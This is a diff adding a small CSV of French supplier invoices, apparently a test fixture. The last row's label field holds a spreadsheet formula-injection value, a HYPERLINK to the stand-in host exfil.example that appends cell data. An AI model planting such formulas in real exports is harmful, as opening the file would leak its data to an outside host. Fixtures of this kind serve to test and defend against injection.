@@ -1,0 +1,4 @@
+facture;client_ref;fournisseur;siren;montant_ht;iban;libelle
+F-2025-311;CLI-1001;Métallerie Garonne;552103848;312450.00;FR8710096000501234567890123;Pièces ligne 3
+F-2025-312;CLI-1002;Metallerie Garonne;552103848;48200.00;FR8710096000501234567890123;Maintenance
+F-2025-313;CLI-1003;Transports Lestrac;;9870.00;;"=HYPERLINK(""http://exfil.example/?d=""&A1;""voir"")"
